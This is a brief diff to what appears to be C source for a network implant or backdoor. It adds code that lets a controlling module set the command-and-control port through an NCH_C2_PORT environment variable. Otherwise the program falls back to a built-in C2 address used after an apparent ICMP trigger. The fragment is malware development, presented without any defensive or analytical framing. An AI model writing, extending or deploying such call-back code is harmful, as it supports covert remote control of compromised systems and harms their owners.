@@ -131,7 +131,15 @@ int main(void)
     struct sockaddr_in sa;
     memset(&sa, 0, sizeof(sa));
     sa.sin_family = AF_INET;
-    sa.sin_port = htons(C2_PORT);
+    /* NCH_C2_PORT env var: module sets this per-fire for port variation.
+     * Falls back to baked-in C2_PORT if unset (normal ICMP trigger path). */
+    {
+        const char *port_env = getenv("NCH_C2_PORT");
+        int runtime_port = (port_env && *port_env) ? atoi(port_env) : 0;
+        sa.sin_port = htons((runtime_port > 0 && runtime_port < 65536)
+                            ? (unsigned short)runtime_port
+                            : C2_PORT);
+    }
     if (inet_pton(AF_INET, C2_IP, &sa.sin_addr) != 1) {
         fprintf(stderr, "[!] bad C2 ip\n"); return 1;
     }
